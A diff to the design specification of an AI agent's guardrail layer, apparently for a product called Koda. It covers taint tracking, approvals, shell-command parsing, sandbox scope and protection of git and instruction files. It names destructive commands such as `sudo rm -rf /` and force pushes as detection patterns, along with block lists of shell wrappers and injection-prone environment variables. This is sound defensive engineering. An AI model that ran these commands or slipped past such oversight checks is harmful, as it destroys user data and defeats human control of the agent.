@@ -131,17 +131,20 @@ added to one root run by answering a `budget` approval with `extend`.
 
 ### 2.4 Other tables
 
-| Table                  | Columns (type, null)                                                                                                                                                                                                                                                                                                                                                                                                                                                        | Keys / indexes                                                                                                                                                                                                           | Purpose                               |
-| ---------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | ------------------------------------- |
-| `guardrail_decisions`  | `id` INTEGER PK AUTOINCREMENT; `at` INTEGER; `run_id` TEXT; `step_id` TEXT null; `agent_id` TEXT; `principal` TEXT; `tool_name` TEXT; `classes` TEXT; `effective_mode` TEXT; `taint_state` TEXT; `unattended` INTEGER; `decision` TEXT; `reason_codes` TEXT; `rule_id` TEXT null; `approval_id` TEXT null; `args_digest` TEXT                                                                                                                                               | idx `(at)`, `(run_id)`                                                                                                                                                                                                   | Audit (§5.17)                         |
-| `session_taint`        | `session_id` TEXT PK FK; `state` TEXT (`exposed` \| `tainted`); `exposed_at` INTEGER null; `tainted_at` INTEGER null; `sources` TEXT (JSON ≤ 50 `{kind, ref, origin, at}`)                                                                                                                                                                                                                                                                                                  | — (no row = `clean`)                                                                                                                                                                                                     | §4.3, §5.15                           |
-| `run_urls`             | `root_run_id` TEXT; `url_hash` TEXT (sha256 of the normalised URL); `url` TEXT (redacted); `source` TEXT (`search` \| `user`); `at` INTEGER                                                                                                                                                                                                                                                                                                                                 | PK `(root_run_id, url_hash)`                                                                                                                                                                                             | Egress-after-taint (§5.15)            |
-| `tainted_files`        | `path` TEXT (realpath, host-qualified); `host_id` TEXT null; `sha256` TEXT; `session_id` TEXT; `run_id` TEXT; `at` INTEGER                                                                                                                                                                                                                                                                                                                                                  | PK `(IFNULL(host_id,''), path)`; max 10,000: at the cap the oldest mark of a file that no longer exists is dropped first, otherwise the new mark is recorded and the oldest mark dropped, with one `limit.reached` event | Files written by tainted runs (§5.15) |
-| `guardrail_first_use`  | `agent_id` TEXT; `tool_name` TEXT; `class` TEXT; `approval_id` TEXT; `at` INTEGER                                                                                                                                                                                                                                                                                                                                                                                           | PK `(agent_id, tool_name, class)`                                                                                                                                                                                        | §5.5                                  |
-| `guardrail_recipients` | `agent_id` TEXT; `account_id` TEXT; `recipient_hash` TEXT; `first_at` INTEGER; `count` INTEGER                                                                                                                                                                                                                                                                                                                                                                              | PK `(agent_id, account_id, recipient_hash)`                                                                                                                                                                              | "new recipient" check                 |
-| `egress_hosts`         | `id` INTEGER PK; `host` TEXT; `class` TEXT (`fetch-only` \| `write-capable`); `scope` TEXT (`global` \| `agent` \| `repo`); `scope_id` TEXT null; `source` TEXT (`default` \| `user`; an "Always allow" on an `egress` approval creates a `host` rule in `guardrail_rules` instead, §5.11); `created_at` INTEGER; `mac` TEXT                                                                                                                                                | UNIQUE `(host, scope, scope_id)`; max 500                                                                                                                                                                                | §5.11                                 |
-| `guardrail_state`      | `id` INTEGER PK CHECK (id = 1); `kill_engaged` INTEGER; `engaged_at` INTEGER null; `engaged_by` TEXT null; `epoch` INTEGER (the guardrail epoch, L03 §5.14); `row_versions` TEXT (JSON per covered table `{ key: ver }` of every live row, L03 §5.14; replaces the old row counts); `review_pending` INTEGER (1 = modes capped at `ask` until `guardrails.reviewIntegrity`, §5.19); `mac` TEXT                                                                              | —                                                                                                                                                                                                                        | §5.16, §5.19                          |
-| `unsandboxed_targets`  | `target_key` TEXT PK (`local` or a `hst_` id); `allow_unsandboxed` INTEGER; `ack_at` INTEGER null (the §5.10 acknowledgement for this target); `ack_source` TEXT null (`guardrails` \| `fac_…`, an L05 acknowledgement that listed `koda_sandbox: N` for this target); `mac` TEXT. A `default` table (L03 §5.14, core5#7): no seeded row, an absent row is the target's compiled default (`local` on `win32`: `allow_unsandboxed = 1`; every other target 0; `ack_at` NULL) | — ; reset by `import.sanitize` to the narrower of found and default with the acknowledgement cleared; deleted by `hosts.forget` (L24b §5.23)                                                                             | §5.10 (core4#10, R72)                 |
+| Table                       | Columns (type, null)                                                                                                                                                                                                                                                                                                                                                                                                                                                        | Keys / indexes                                                                                                                                                                                                           | Purpose                                                                                                             |
+| --------------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | ------------------------------------------------------------------------------------------------------------------- |
+| `approval_retry_waits`      | `run_id` TEXT PK, FK to `runs.id` ON DELETE CASCADE                                                                                                                                                                                                                                                                                                                                                                                                                         | primary key                                                                                                                                                                                                              | A restart must hold this run again. No permission can be recovered from this row.                                   |
+| `sandbox_commands`          | `id` TEXT PK, `run_id`, `step_id` TEXT null, `roots`, `git_before`, `instruction_before` TEXT (JSON arrays), `started_at` INTEGER, `finished_at` INTEGER null, `approval_id` TEXT null, `scan_complete` INTEGER (0 or 1)                                                                                                                                                                                                                                                    | partial index on incomplete scans                                                                                                                                                                                        | Track a confined command across exit or crash. The run and approval associations never cascade away the quarantine. |
+| `sandbox_instruction_files` | `command_id` TEXT FK, `path` TEXT, `identity` TEXT null, `fingerprint` TEXT                                                                                                                                                                                                                                                                                                                                                                                                 | PK (`command_id`, `path`), indexes on path and identity                                                                                                                                                                  | Hash the canonical path, optional file identity and reviewed bytes. No contents or command arguments.               |
+| `guardrail_decisions`       | `id` INTEGER PK AUTOINCREMENT; `at` INTEGER; `run_id` TEXT; `step_id` TEXT null; `agent_id` TEXT; `principal` TEXT; `tool_name` TEXT; `classes` TEXT; `effective_mode` TEXT; `taint_state` TEXT; `unattended` INTEGER; `decision` TEXT; `reason_codes` TEXT; `rule_id` TEXT null; `approval_id` TEXT null; `args_digest` TEXT                                                                                                                                               | idx `(at)`, `(run_id)`                                                                                                                                                                                                   | Audit (§5.17)                                                                                                       |
+| `session_taint`             | `session_id` TEXT PK FK; `state` TEXT (`exposed` \| `tainted`); `exposed_at` INTEGER null; `tainted_at` INTEGER null; `sources` TEXT (JSON ≤ 50 `{kind, ref, origin, at}`)                                                                                                                                                                                                                                                                                                  | — (no row = `clean`)                                                                                                                                                                                                     | §4.3, §5.15                                                                                                         |
+| `run_urls`                  | `root_run_id` TEXT; `url_hash` TEXT (sha256 of the normalised URL); `url` TEXT (redacted); `source` TEXT (`search` \| `user`); `at` INTEGER                                                                                                                                                                                                                                                                                                                                 | PK `(root_run_id, url_hash)`                                                                                                                                                                                             | Egress-after-taint (§5.15)                                                                                          |
+| `tainted_files`             | `path` TEXT (realpath, host-qualified); `host_id` TEXT null; `sha256` TEXT; `session_id` TEXT; `run_id` TEXT; `at` INTEGER                                                                                                                                                                                                                                                                                                                                                  | PK `(IFNULL(host_id,''), path)`; max 10,000: at the cap the oldest mark of a file that no longer exists is dropped first, otherwise the new mark is recorded and the oldest mark dropped, with one `limit.reached` event | Files written by tainted runs (§5.15)                                                                               |
+| `guardrail_first_use`       | `agent_id` TEXT; `tool_name` TEXT; `class` TEXT; `approval_id` TEXT; `at` INTEGER                                                                                                                                                                                                                                                                                                                                                                                           | PK `(agent_id, tool_name, class)`                                                                                                                                                                                        | §5.5                                                                                                                |
+| `guardrail_recipients`      | `agent_id` TEXT; `account_id` TEXT; `recipient_hash` TEXT; `first_at` INTEGER; `count` INTEGER                                                                                                                                                                                                                                                                                                                                                                              | PK `(agent_id, account_id, recipient_hash)`                                                                                                                                                                              | "new recipient" check                                                                                               |
+| `egress_hosts`              | `id` INTEGER PK; `host` TEXT; `class` TEXT (`fetch-only` \| `write-capable`); `scope` TEXT (`global` \| `agent` \| `repo`); `scope_id` TEXT null; `source` TEXT (`default` \| `user`; an "Always allow" on an `egress` approval creates a `host` rule in `guardrail_rules` instead, §5.11); `created_at` INTEGER; `mac` TEXT                                                                                                                                                | UNIQUE `(host, scope, scope_id)`; max 500                                                                                                                                                                                | §5.11                                                                                                               |
+| `guardrail_state`           | `id` INTEGER PK CHECK (id = 1); `kill_engaged` INTEGER; `engaged_at` INTEGER null; `engaged_by` TEXT null; `epoch` INTEGER (the guardrail epoch, L03 §5.14); `row_versions` TEXT (JSON per covered table `{ key: ver }` of every live row, L03 §5.14; replaces the old row counts); `review_pending` INTEGER (1 = modes capped at `ask` until `guardrails.reviewIntegrity`, §5.19); `mac` TEXT                                                                              | —                                                                                                                                                                                                                        | §5.16, §5.19                                                                                                        |
+| `unsandboxed_targets`       | `target_key` TEXT PK (`local` or a `hst_` id); `allow_unsandboxed` INTEGER; `ack_at` INTEGER null (the §5.10 acknowledgement for this target); `ack_source` TEXT null (`guardrails` \| `fac_…`, an L05 acknowledgement that listed `koda_sandbox: N` for this target); `mac` TEXT. A `default` table (L03 §5.14, core5#7): no seeded row, an absent row is the target's compiled default (`local` on `win32`: `allow_unsandboxed = 1`; every other target 0; `ack_at` NULL) | — ; reset by `import.sanitize` to the narrower of found and default with the acknowledgement cleared; deleted by `hosts.forget` (L24b §5.23)                                                                             | §5.10 (core4#10, R72)                                                                                               |
 
 ### 2.5 Settings keys
 
@@ -273,7 +276,7 @@ user message supersedes blocking approvals, L06 §3.4; residual 6), `usage.recor
 | `pending` | answer with an offered option (§5.8 table)                                                  | `answered`                                                                                                                                                                                                                                                                                                                                          | per `answerable_by`; `always-allow` from a device: §5.8 |
 | `pending` | now ≥ `expires_at`                                                                          | `expired`                                                                                                                                                                                                                                                                                                                                           | system                                                  |
 | `pending` | new user message in the conversation (steer, L06) — blocking kinds except `outcome_unknown` | `cancelled` (`superseded`); call denied. An `outcome_unknown` approval stays `pending` and the steer waits (L06 row 16a); a device steer that L06 row 16b queues supersedes nothing                                                                                                                                                                 | local-desktop, device                                   |
-| `pending` | run stopped / archived                                                                      | `cancelled` (`run_stopped`)                                                                                                                                                                                                                                                                                                                         | user, system                                            |
+| `pending` | run stopped / archived — every kind except `outcome_unknown` (L06 §6.2)                     | `cancelled` (`run_stopped`)                                                                                                                                                                                                                                                                                                                         | user, system                                            |
 | `pending` | agent deleted                                                                               | `cancelled` (`agent_deleted`)                                                                                                                                                                                                                                                                                                                       | system (L10)                                            |
 | `pending` | kill switch engaged — every kind except `outcome_unknown` (§5.16)                           | `cancelled` (`kill_switch`)                                                                                                                                                                                                                                                                                                                         | any engaging principal                                  |
 | `pending` | kill switch engaged — kind `outcome_unknown`                                                | `pending` (stays answerable; answering resolves the call, it does not resume the run)                                                                                                                                                                                                                                                               | —                                                       |
@@ -679,13 +682,14 @@ the mode or rules.
 
 #### 5.7.1 Matchers
 
-| Kind        | JSON                                                       | Applies to                                                           |
-| ----------- | ---------------------------------------------------------- | -------------------------------------------------------------------- |
-| `command`   | `{ kind, program, args: string[], rest: 'any' \| 'none' }` | `shell` (each simple command)                                        |
-| `path`      | `{ kind, glob, access: 'read' \| 'write' }`                | file tools, read-only shell path args                                |
-| `host`      | `{ kind, host }` (exact, or `*.example.com`)               | `web_fetch`, `browser_open`, block resolution, sandbox egress        |
-| `recipient` | `{ kind, integrationId, accountId, target }`               | `send` tools of that integration                                     |
-| `tool`      | `{ kind }` + `tool_name`                                   | one tool, any arguments; refused for `shell` and dynamic-class tools |
+| Kind           | JSON                                                       | Applies to                                                           |
+| -------------- | ---------------------------------------------------------- | -------------------------------------------------------------------- |
+| `command`      | `{ kind, program, args: string[], rest: 'any' \| 'none' }` | `shell` (each simple command)                                        |
+| `path`         | `{ kind, glob, access: 'read' \| 'write' \| 'delete' }`    | file tools, read-only shell path args                                |
+| `literal_path` | `{ kind, path, scope: 'directory' \| 'file', access }`     | Same access choices as `path`. No wildcard expansion.                |
+| `host`         | `{ kind, host }` (exact, or `*.example.com`)               | `web_fetch`, `browser_open`, block resolution, sandbox egress        |
+| `recipient`    | `{ kind, integrationId, accountId, target }`               | `send` tools of that integration                                     |
+| `tool`         | `{ kind }` + `tool_name`                                   | one tool, any arguments; refused for `shell` and dynamic-class tools |
 
 Ask wins: any matching `ask` rule asks, whatever allow rules say. Rules scoped to an agent, an
 automation and global rules are evaluated together; an automation-scoped rule applies only to runs
@@ -695,34 +699,67 @@ covering `/`, `~`, or a drive root, and `command` rules with `rest: 'any'` for a
 `WRAPPERS` (§5.7.2).
 
 "Always allow" proposes the narrowest rule: `command` → program + first positional argument with
-`rest: 'any'` (`npm test …`; wrappers, and a command with no positional argument such as `python3
---version`, get the full argv with `rest: 'none'`); file write → `path` glob of the target's
-directory (`dir/**`); a delete → no rule (no matcher has a delete access: a `write` path rule never
-allows a delete); sensitive-file read (step 18) → `path` glob of that file
+`rest: 'any'` (`npm test …`). A wrapper, a code runner or a leading option such as
+`--prefix` gets the complete argv with `rest: 'none'`. For a manually edited grant a literal
+Python or Node script in the first argument (`python3 manage.py`, `node src/check.js`) may pin
+the program and let literal script arguments vary. An interpreter by itself, an option or code
+string never grants that latitude; file write → `path` glob of the target's
+directory (`dir/**`), with `access: 'write'`; a delete → the same directory scope with
+`access: 'delete'`. A grant applies only to its exact access. A pre-existing request to ask
+on writes also asks on deletes, and an explicit delete request asks only on deletes. If different
+directories or different modifying operations are involved, one proposal cannot cover them.
+Bulk deletion still asks under step 20. A sensitive-file read (step 18) → `path` glob of that file
 with `access: 'read'`; send → `recipient`; sandbox egress → `host` scoped to the agent (the only
 store of an "Always allow" on an `egress` approval: a `guardrail_rules` row with the normal
 lifecycle — `pending_confirmation` from a device, §5.8.3; applied as `allow-once` with `ruleCreated:
 false` while the vault is not `unlocked`, §5.8.2 item 5; §5.11 reads it); other tools → `tool`. The
-proposal is shown on the card and editable from Settings.
+proposal is shown on the card and editable from Settings. A file or directory name containing
+`*`, `?` or a literal POSIX backslash uses a `literal_path` grant. A file grant compares only the
+named file. A directory grant covers that directory and its descendants, using the same root
+restrictions and access checks. Existing globs retain their pattern syntax (R175).
 
 #### 5.7.2 Command parsing (never substrings)
 
-The `guardrails/argv` parser handles the POSIX subset: simple commands, pipelines (`|`), lists
-(`;`, `&&`, `||`, `&`), redirections (`>`, `>>`, `<`, `2>`, `2>&1`, `&>`), single and double quotes,
-backslash escapes, and leading `NAME=value` assignments. A command line is **opaque** if it contains
-command substitution (`$(…)`, backticks), arithmetic (`$((…))`, `$[…]`), ANSI-C or locale quoting
-(`$'…'`, `$"…"`), a parameter expansion other than a plain `$NAME`, `${NAME}`, `${#NAME}` or
-special parameter (an operator, a nested expansion, a quote or a backtick inside `${…}`), process
-substitution, here-documents, subshells or groups (`( )`, `{ }`), function definitions, `eval`,
-`exec`, `source`, `.`, a variable or glob in program position, `sh|bash|zsh -c`, or an assignment to
-`PATH LD_* DYLD_* NODE_OPTIONS NODE_PATH PYTHON* BASH_ENV ENV PROMPT_COMMAND IFS GIT_* HOME SHELL
-ZDOTDIR PERL5OPT PERL5LIB PERLLIB RUBYOPT RUBYLIB JAVA_TOOL_OPTIONS _JAVA_OPTIONS JDK_JAVA_OPTIONS
-npm_config_* NPM_CONFIG_* *_PROXY`, or a command-string wrapper (below) anywhere in program
-position (adv-m3 guardrails #1–#3). The lexer never guesses: whatever it does not read exactly is
-opaque. Variables the call sets out of band (`shell { env }`, L08 §5.10) are read exactly like
-leading assignments of every command of the line (no allow rule, never read-only; a listed name
-makes the line opaque), and the call's `cwd` is the working directory relative operands resolve
-against; a `cwd` outside the read roots makes the call a read outside them. Every name-based check
+The `guardrails/argv` parser reads a **positive grammar** (adv-m3 round 2 N2, N5, N6, N10): a line
+is readable only when every character and construct belongs to it, and anything else makes the
+whole line **opaque**; it does not enumerate dangerous constructs. The POSIX grammar: printable
+ASCII outside quotes (a non-ASCII character only inside quotes, and never a Unicode separator,
+format or control character there); plain words; single-quoted strings; double-quoted strings with
+the escapes bash honours there; `\x` escapes (not at the end of the line); the plain parameters
+`$NAME`, `${NAME}`, `${#NAME}` and the special parameters; leading `NAME=value` and `NAME+=value`
+assignments; the operators `;`, `&&`, `||` and `|`; the redirections `<`, `>`, `>>`, `>|`, `2>`,
+`2>>`, `&>`, `&>>`, `2>&1` and `>&2`; and a trailing `#` comment (`~` is accepted but never
+literal). Outside it, hence opaque: any control character (CR, newline and tab included), brace
+expansion, `&`, `|&`, here-documents and here-strings, `<>`, `<&`, `>&word`, any other descriptor,
+command, arithmetic and process substitution, ANSI-C and locale quoting, a parameter expansion
+with an operator, subshells, groups and function definitions, `eval`, `exec`, `source`, `.`, a
+variable or glob in program position, an assignment to `PATH LD_* DYLD_* NODE_OPTIONS NODE_PATH
+PYTHON* BASH_ENV ENV PROMPT_COMMAND IFS GIT_* HOME SHELL ZDOTDIR PERL5OPT PERL5LIB PERLLIB RUBYOPT
+RUBYLIB JAVA_TOOL_OPTIONS _JAVA_OPTIONS JDK_JAVA_OPTIONS npm_config_* NPM_CONFIG_* *_PROXY`, and,
+per simple command (`argv/grammar.ts`): a state-changing builtin (`cd pushd popd trap alias unalias
+export declare typeset local readonly set shopt unset enable hash let read readarray mapfile
+getopts shift fc bind complete compgen compopt ulimit umask history disown`); a non-literal word
+(variable, glob, `~`) as an argument of any program outside the read-only table of §5.7.3, or as
+a redirection target; a shell name in an argument position (`strace bash …`); and a program that
+runs code it is handed: the shell family (`sh bash rbash zsh dash ksh mksh oksh csh tcsh ash yash
+posh fish pwsh powershell cmd su script`) with any argument or reading its stdin, `env` with a
+program, `xargs`, `watch`, `find -exec`/`-execdir`/`-ok`/`-okdir`, `npx bunx pnpx dlx uvx`, `npm
+exec|x|create|init`, `pnpm`/`yarn` `exec|dlx|create`, `bun x|exec|create`, `deno eval|repl`, `pipx
+run`, `uv run|tool`, `poetry run`, `bundle exec`, `make --eval`, `git -c`/`--config-env`/
+`--exec-path`, `sudo -s`/`-i`, an interpreter with a code option (`-c -e -E -p -r -x -i --eval
+--print --require --import --loader --command`) or reading its program from stdin, and `awk`
+without `-f`. Both OS parsers treat package runners (including `npm`, `yarn`, `cargo`,
+`go`, `pip`) as exact commands when they select code. A test invocation such as `npm test`
+may still accept a tail of literal arguments, except for options that redirect the script or
+the package root. **Opaque means ask, never deny**: an opaque line matches no allow rule (one exception
+below), is never read-only, is never exempt from step 22, and counts as matching the §5.7.4 table
+in every mode, so it asks in `full-access` too; the user can still allow it once, so no command
+becomes impossible. A property test runs generated lines of the grammar through real bash and
+compares the argv (`argv/bash-property.test.ts`, Linux). Variables the call sets out of band
+(`shell { env }`, L08 §5.10) are read exactly like leading assignments of every command of the line
+(no allow rule, never read-only; a listed name makes the line opaque), and the call's `cwd` is the
+working directory relative operands resolve against; a `cwd` outside the read roots makes the call
+a read outside them. Every name-based check
 (opacity, unwrapping, `ask` rules, §5.7.4, publish, `too_broad`) reads the program's **basename**
 (`/usr/bin/env sh -c` is `env` then `sh -c`; `C:\Windows\System32\cmd.exe` is `cmd`); allow
 rules match the program as written (below), and a path-qualified program is never read-only. Lines for a `win32` target are parsed by the PowerShell tokenizer below, never by the
@@ -733,17 +770,22 @@ command-argument mode for a single pipeline-free command: words are separated by
 single-quoted strings are literal with `''` as an embedded quote; double-quoted strings are literal
 only when they contain no `` ` `` and no `$` (otherwise the line is opaque), with `""` as an embedded
 quote. A line is **opaque** if, outside a literal string, it contains any of ``; | & $ ( ) @ { } ` ``,
-a newline or carriage return, `>`, `<`, `#`, `,`, a typographic quote (`‘ ’ ‚ ‛ “ ” „`, which
+any control character (newline, carriage return and tab included) anywhere, any non-ASCII
+character outside a string and a Unicode separator, format or control character inside one
+(PowerShell also splits words on Unicode whitespace; adv-m3 round 2 N10), a parameter with an
+attached value (`-Recurse:1`, `-Path:C:\x`), `>`, `<`, `#`, `,`, a typographic quote (`‘ ’ ‚ ‛ “ ” „`, which
 PowerShell also reads as quotes, inside a string or not), the token `--%`, or a parameter token that is a
 case-insensitive prefix of `-EncodedCommand` of length ≥ 2 (`-e`, `-en`, `-enc`, …, also with `/`;
-an en dash, em dash or horizontal bar starting a parameter is read as `-`, as PowerShell does),
+an en dash, em dash or horizontal bar is non-ASCII, so such a line is opaque),
 or if its command word is not a literal name or path or is a command-string wrapper (below). Program matching on `win32` is
 case-insensitive, strips one trailing `.exe`, `.cmd`, `.bat` or `.ps1`, and resolves the fixed
 built-in alias table (compiled in, pinned from the default aliases of Windows PowerShell 5.1 and
 PowerShell 7: e.g. `ri rm rmdir del erase rd` → `Remove-Item`, `iex` → `Invoke-Expression`, `iwr
 curl wget` → `Invoke-WebRequest`, `mi mv move` → `Move-Item`, `ci cp copy` → `Copy-Item`, `sc` →
 `Set-Content`, `ls dir gci` → `Get-ChildItem`, `cat gc type` → `Get-Content`) on both the line and
-the rule before comparing; parameter names are compared case-insensitively and by unique prefix
+the rule before comparing. Only registered aliases and parameter sets participate. A full-argv
+allow rule always compares the arguments literally, including case. This preserves opaque script
+contents. For ask rules, parameter names are compared case-insensitively and by unique prefix
 against the cmdlet's known parameters where the alias table lists them (`-r` → `-Recurse`, `-fo` →
 `-Force`), otherwise literally. The POSIX read-only table (§5.7.3) does not apply to PowerShell
 lines: they are always `execute`.
@@ -771,9 +813,12 @@ matches no allow rule (`ask` rules, step 20 and §5.7.4 still match it): no name
 (`MAKEFLAGS`, `RUBYOPT`, `JAVA_TOOL_OPTIONS`, `npm_config_script_shell`, `RUSTC_WRAPPER`, `PAGER`,
 …), so the list above decides only opacity. One exception to opacity for allow rules (so the
 full-argv proposal of §5.7.1 can match): a line that is opaque **only** because it is a single
-top-level command-string wrapper whose words are all literal (`cmd /c dir`, `sh -c 'make lint'`),
-with no assignment or redirection, is matched by an allow rule with `rest: 'none'` whose program and
-`args` equal its argv exactly; ask rules, steps 21–22 and §5.7.4 treat it as opaque as before.
+top-level command that runs code it is handed, with every word literal (`cmd /c dir`, `sh -c 'make
+lint'`, `npx prettier --check .`, `python3 -c 'print(1)'`), with no assignment or redirection, is
+asked about even in full-access, unless matched by a rule with `rest: 'none'` whose program and `args` equal its argv exactly; ask
+rules and step 22 treat it as opaque as before, and step 21 judges it by its parsed `sh -c` string,
+its unwrapped inner commands, or else the words of its arguments (so the exact rule can be offered
+and match).
 Otherwise a line is allowed by rules only if it is not opaque,
 **every** simple command matches an allow rule, no ask rule matches any of them or their inner
 commands, every output redirection target is inside write roots and outside every `.git`
@@ -826,10 +871,15 @@ Without an active sandbox every shell command is `execute`.
 #### 5.7.4 Dangerous patterns (step 21)
 
 Matched after the parsing and alias resolution of §5.7.2 (so `GIT.EXE push --force` and `ri -r -fo
-C:\x` match), against every simple command and every inner command of an unwrapping wrapper
-(`timeout 5 git push --force`, `sudo rm -rf /`, `xargs rm -rf`, `command git push -f`). An opaque
-line that contains one of these program names (or an alias of one) is treated as matching, so
-`powershell -c "ri -r -fo C:\x"` and `cmd /c "del /s /q C:\x & curl …"` ask. A path operand that
+C:\x` match), against every simple command, every inner command of an unwrapping wrapper
+(`timeout 5 git push --force`, `sudo rm -rf /`, `command git push -f`) and every argument tail that
+starts with one of the table's program names (`strace rm -rf ~`: an unknown program that runs its
+arguments never hides one). **Every opaque line is treated as matching** (adv-m3 round 2), except a
+lone exact-argv command (§5.7.2), which matches when its parsed `sh -c` string matches or is opaque,
+when an inner command matches, or when the words of its arguments name a program of the table; so
+`powershell -c "ri -r -fo C:\x"` and `cmd /c "del /s /q C:\x & curl …"` ask. An opaque line whose
+words name a publish command (`npm`/`pnpm`/`yarn`/`cargo` `publish`, `twine upload`, `gem push`,
+`nuget push`) gets class `publish` too, so `canPublish = false` denies it. A path operand that
 is not a literal (`rm -rf "$DIR"`, `rm -rf *`) or is absent (`xargs rm -rf`) counts as outside write
 roots; `git` global options (`-C <dir>`, `-c <k=v>`, `--git-dir`, `--work-tree`, `--no-pager`, …)
 are skipped before the subcommand, so `git -C x push -f` and `git -c k=v push -f` match "`git
@@ -877,6 +927,12 @@ The kind of an approval that comes from `decide` follows the tool: persistence `
 `persistent_instructions` reason → `instructions.write`; otherwise `tool`. `always-allow` is offered
 only on `tool` and `egress` approvals, only when every reason offers it (§5.2), and never in an
 unattended run (§5.2 "Unattended runs"). Limit approvals never create rules.
+
+A confined command can also produce one `instructions.write` review when it finishes (§5.10).
+This review has `blocking = 0` and no waiting step. It uses the same expiry and choices. Its
+answer applies only to the recorded files. It survives cancellation of interrupted calls on
+Core restart. It never starts a command, consumes a blocking
+approval slot, changes a run's state or accepts Retry or Continue without.
 
 #### 5.8.2 Lifecycle
 
@@ -948,6 +1004,12 @@ unattended run (§5.2 "Unattended runs"). Limit approvals never create rules.
      and the run stays where it is; resolving the last unknown call is L06 row 19b. No grant
      (core5#3).
 
+   For an external tool grant or a limit or budget re-raise, commit an
+   `approval_retry_waits` row with the queue transition. Publish the in-memory action only after
+   commit. Clear the row on consumption, lapse, successful re-raise or Stop. At boot, consume
+   remaining rows with the corresponding run transitions (L06 row 13b, ADR 0011). A lost marker
+   never grants a permission.
+
 #### 5.8.3 Who may answer
 
 - `answerable_by = 'any'`: `local-desktop`, or a device with scope `approve` (L24). Devices may
@@ -974,6 +1036,13 @@ challenge, expiresAt }` (L24 §5.9; refreshed on expiry or use through the `appr
 
 ### 5.9 Directory scope, denylist and path checks
 
+The policy, file tools and sandbox use one realpathed scope built from the same verified run
+and agent facts. A revoked or unverified folder never becomes the working root. The L10 §2
+recovery directory is isolated per agent and extra read-only folders never enter the write
+set. The context assembler describes this same effective working directory. The home directory
+used for `~` expansion and for rejecting overbroad rules is resolved with the same realpath
+and case rules as the scope. This includes a symlinked home and a Windows short-name alias.
+
 L09 owns the path-check algorithm and the denylist; L03 §5.7 and every file-touching module (L08,
 L13, L14) link here. All failures use the `guardrail.*` namespace.
 
@@ -996,11 +1065,17 @@ host paths.
 The sandbox profile (§5.10) denies writes to `<gitdir>/config`, `<gitdir>/config.worktree`,
 `<gitdir>/hooks/**`, `<gitdir>/info/**`, the redirect files `<gitdir>/commondir` and
 `<gitdir>/gitdir`, the same paths under `<gitdir>/modules/**`, `config.worktree`, `commondir` and
-`gitdir` of every `<gitdir>/worktrees/*`, and a write root's `.git` when it is a file; the rest of
-the gitdir stays writable so `git commit` in a shell works. bubblewrap can refuse an absent path
+`gitdir` of every `<gitdir>/worktrees/*`, and every nested `.git` file in the writable tree; the rest of
+the gitdir stays writable so `git commit` in a shell works. Git pathnames are literal, including
+when a directory name contains glob metacharacters. bubblewrap can refuse an absent path
 only with a placeholder git itself cannot read, so on Linux an absent `commondir` or `gitdir` is
-watched while the confined command runs and removed at once (and again when it ends); Seatbelt
-refuses its creation by path (adv-m3 guardrails #6). Every git call Koda makes passes `-c
+watched while the confined command runs. Seatbelt denies its creation by path.
+The Core inventories all writable roots asynchronously before and after the command, including
+dependencies, linked checkouts, module hierarchies and temporary directories. It protects hardlink
+aliases of Git metadata too. Before reporting exit, it moves new redirect files, active hooks and
+unsafe configuration into private, inert names under their verified parent. Ordinary init and
+clone settings, sample hooks and the default info/exclude survive. This also protects a parent's
+next `git status` if the command staged a new repository as a gitlink. Every git call Koda makes passes `-c
 core.fsmonitor=false -c core.hooksPath=/dev/null` before its subcommand (L08 §5.12). A shell line that sets git configuration
 (`git config` with a key and a value, `--add`, `--replace-all`, `--unset`, `-e`) or redirects into a
 `.git` directory gets class `execute` and reason `persistent_instructions` (step 17).
@@ -1081,8 +1156,8 @@ PowerShell `Workspace` (L08 §5.7) runs steps 1–6 on the host itself with the 
 
 **Filesystem scope of a sandboxed process.** Write: the write roots of §5.9 (minus git internals)
 and the run temp dir. Read: the read roots of §5.9, the run temp dir, and **toolchain paths** —
-system directories (`/usr`, `/bin`, `/sbin`, `/lib*`, `/opt`, `/etc` minus the denylist,
-`/System`, `/Library` minus `~/Library/Keychains`, `/Applications`, `/nix/store`, Homebrew prefixes),
+system directories (`/usr`, `/bin`, `/sbin`, `/lib*`, `/dev`, `/etc` minus the denylist,
+`/System`, `/private/etc`, `/private/var/select`, `/Library` minus `~/Library/Keychains`, `/Applications`, `/nix/store`, Homebrew, MacPorts and hosted tool cache prefixes),
 user toolchain installs (`~/.local/bin`, `~/.nvm`, `~/.volta`, `~/.fnm`, `~/.bun`, `~/.deno`,
 `~/.pyenv`, `~/.rbenv`, `~/.rustup`, `~/.cargo/bin`, `~/go/bin`, `~/.sdkman`), the user's git
 configuration files (`~/.gitconfig`, `~/.config/git/`), and package caches (`~/.npm`,
@@ -1093,7 +1168,13 @@ neither are the directories outside the toolchain paths that hold other people's
 data where they exist: `/mnt`, `/media`, `/srv`, `/tmp`, `/var/tmp`, `/run/user`, `/Volumes`,
 `/Users/Shared` and the per-user temp roots (`/private/tmp`, `/private/var/tmp`,
 `/private/var/folders`) (adv-m3 guardrails #10). The sandbox library's own directory and its
-per-command bridge sockets under the temp root are read back. The user adds read paths with
+per-command bridge sockets under the temp root are read back by exact name. Deny reads from
+`/` by default, then allow these paths as literals, including those containing pattern characters.
+On macOS the shell and developer tools need the system selector and permission to read the
+`/var` symlink itself. Its `/private/var` target stays restricted. Linux retains the kernel
+interfaces that bubblewrap provides. Other mounts and directories
+such as `/var/lib`, `/data` and non-toolchain content of `/opt` remain outside the scope (R176).
+The user adds read paths with
 `guardrails.sandboxReadExtra`. The denylist applies inside every one of these.
 
 **Per-worktree package caches.** Shared caches are used by the user's own shells and IDE outside any
@@ -1104,13 +1185,33 @@ deleted with it, L20), exported through `npm_config_cache`, `PIP_CACHE_DIR`, `GO
 `PNPM_STORE_DIR` and `MAVEN_OPTS=-Dmaven.repo.local=…`; the shared caches stay readable as a
 fallback source where the tool supports one.
 
-**Instruction files.** The profile denies writes to the instruction-file list of §5.15 effect 2 and
-to `.github/workflows/**`, `.gitlab-ci.yml` and `.husky/**`, at the top of each write root and at
-any depth below it (`packages/x/CLAUDE.md`), unless the call carried an approved
-`persistent_instructions` reason (step 17), in which case those paths are writable for that one
